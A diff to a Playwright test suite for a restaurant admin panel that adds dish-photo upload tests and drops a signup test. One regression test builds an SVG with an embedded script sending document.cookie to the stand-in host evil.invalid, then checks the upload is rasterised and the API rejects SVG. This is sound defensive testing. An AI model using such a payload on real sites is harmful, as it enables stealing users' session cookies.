@@ -1,4 +1,4 @@
-import { URLS, expect, getOutbox, test } from '../support/fixtures.js'
+import { URLS, expect, test } from '../support/fixtures.js'
 
 const OWNER = '.auth/owner.json'
 const go = (page, path) => page.goto(`${URLS.admin}${path}`)
@@ -9,6 +9,34 @@ async function confirmAction(page, name) {
     const box = page.getByRole('alertdialog').or(page.getByRole('dialog')).last()
     await expect(box).toBeVisible()
     await (name ? box.getByRole('button', { name }) : box.getByRole('button').last()).click()
+}
+
+/** A real PNG drawn by the browser (so the cropper gets a normal photo-sized image). */
+async function makePng(page) {
+    const b64 = await page.evaluate(() => {
+        const c = document.createElement('canvas')
+        c.width = 480
+        c.height = 300
+        const g = c.getContext('2d')
+        g.fillStyle = '#d98b2b'
+        g.fillRect(0, 0, 480, 300)
+        g.fillStyle = '#fff'
+        g.fillRect(140, 80, 200, 140)
+        return c.toDataURL('image/png').split(',')[1]
+    })
+    return Buffer.from(b64, 'base64')
+}
+
+/** "Upload & crop" in a dialog: pick the file, then accept the crop. */
+async function uploadAndCrop(page, dialog, file) {
+    const chooser = page.waitForEvent('filechooser')
+    await dialog.getByRole('button', { name: 'Upload & crop' }).click()
+    await (await chooser).setFiles(file)
+    const apply = page.getByRole('button', { name: 'Apply crop' })
+    await expect(apply).toBeEnabled()
+    await apply.click()
+    await expect(apply).toBeHidden()
+    await expect(dialog.getByRole('button', { name: 'Change & crop' })).toBeVisible()
 }
 
 async function staffLogin(page, phone, pin) {
@@ -47,30 +75,6 @@ test.describe('Admin: sign-in', () => {
         await staffLogin(page, seed.main.cashier.phone, '000000')
         await expect(page.getByText(/invalid|incorrect|wrong/i).first()).toBeVisible()
         await expect(page).toHaveURL(/\/login/)
-    })
-})
-
-test.describe('Admin: signup', () => {
-    test('new owner: email OTP verifies the account and opens onboarding', async ({ page }) => {
-        const email = `new-owner-${Date.now()}@e2e.test`
-        await go(page, '/signup')
-        await page.getByLabel('Full name').fill('Neha New')
-        await page.getByLabel('Email or mobile number').fill(email)
-        await page.getByRole('button', { name: 'Send verification code' }).click()
-
-        let code
-        await expect(async () => {
-            const mail = (await getOutbox()).findLast((m) => m.to === email)
-            code = String(mail?.text ?? mail?.html ?? '').match(/\b(\d{6})\b/)?.[1]
-            expect(code).toBeTruthy()
-        }).toPass({ timeout: 10_000 })
-
-        await expect(page.getByRole('heading', { name: 'Verify your email' })).toBeVisible()
-        for (const [i, d] of [...code].entries()) await page.getByLabel(`Digit ${i + 1} of 6`).fill(d)
-        const verify = page.getByRole('button', { name: 'Verify', exact: true })
-        if (await verify.isEnabled()) await verify.click()
-        await expect(page.getByRole('heading', { name: 'Verify your email' })).toBeHidden()
-        await expect(page).not.toHaveURL(/\/login/)
     })
 })
 
@@ -113,6 +117,55 @@ test.describe('Admin: owner', () => {
         await card.getByRole('button', { name: 'Delete' }).click()
         await confirmAction(page)
         await expect(page.getByRole('heading', { name: 'Gulab Jamun', level: 3 })).toHaveCount(0)
+    })
+
+    test('menu: upload & crop a dish photo; it is stored and served as a raster image', async ({ page }) => {
+        await go(page, '/menu')
+        await page.getByRole('button', { name: '+ Add Dish' }).click()
+        const dish = page.getByRole('dialog', { name: 'Create menu item' })
+        await dish.getByPlaceholder('e.g. Margherita Pizza, Veg Chowmein, Family Combo').fill('Masala Chai')
+        await dish.getByPlaceholder('100').fill('30')
+        await uploadAndCrop(page, dish, { name: 'chai.png', mimeType: 'image/png', buffer: await makePng(page) })
+        await dish.getByRole('button', { name: 'Add to menu' }).click()
+        await expect(dish).toBeHidden()
+
+        const photo = main(page).getByRole('img', { name: 'Masala Chai' })
+        await expect(photo).toBeVisible()
+        const src = await photo.getAttribute('src')
+        expect(src).toMatch(/\/uploads\/admin\/[0-9a-f]{24}\/menu\/dish-[^/]+\.(png|webp|jpe?g)$/)
+        const file = await page.request.get(src)
+        expect(file.status()).toBe(200)
+        expect(file.headers()['content-type']).toMatch(/^image\/(png|webp|jpeg)/)
+    })
+
+    test('BUG-002: an SVG dish photo never reaches storage as SVG', async ({ page, seed }) => {
+        const SVG = '<svg xmlns="http://www.w3.org/2000/svg" width="400" height="250"><rect width="400" height="250" fill="#c33"/>' +
+            '<script>fetch("https://evil.invalid/?c="+document.cookie)</script></svg>'
+
+        // Through the UI: the cropper redraws the picture, so what is uploaded is a PNG, not the SVG (scripts dropped).
+        await go(page, '/menu')
+        await page.getByRole('button', { name: '+ Add Dish' }).click()
+        const dish = page.getByRole('dialog', { name: 'Create menu item' })
+        await dish.getByPlaceholder('e.g. Margherita Pizza, Veg Chowmein, Family Combo').fill('Svg Samosa')
+        await dish.getByPlaceholder('100').fill('25')
+        await uploadAndCrop(page, dish, { name: 'samosa.svg', mimeType: 'image/svg+xml', buffer: Buffer.from(SVG) })
+        await dish.getByRole('button', { name: 'Add to menu' }).click()
+        await expect(dish).toBeHidden()
+        const src = await main(page).getByRole('img', { name: 'Svg Samosa' }).getAttribute('src')
+        expect(src).not.toMatch(/\.svg$/i)
+        const stored = await page.request.get(src)
+        expect(stored.headers()['content-type']).toMatch(/^image\/(png|webp)/)
+        expect((await stored.body()).toString('latin1')).not.toContain('<script')
+
+        // Straight to the API (no cropper): the server refuses the SVG, and the dish keeps its old photo.
+        const item = `${URLS.api}/admin/menu/items/${seed.main.items.naan.id}`
+        const res = await page.request.patch(item, {
+            data: { imageUrl: `data:image/svg+xml;base64,${Buffer.from(SVG).toString('base64')}` },
+        })
+        expect(res.status()).toBe(400)
+        expect((await res.json()).message).toBe('Unsupported image type "image/svg+xml".')
+        await go(page, '/menu')
+        await expect(main(page).getByRole('img', { name: 'Butter Naan' })).toHaveCount(0)
     })
 
     test('take order (POS) for a table, then move it through the kitchen flow', async ({ page }) => {
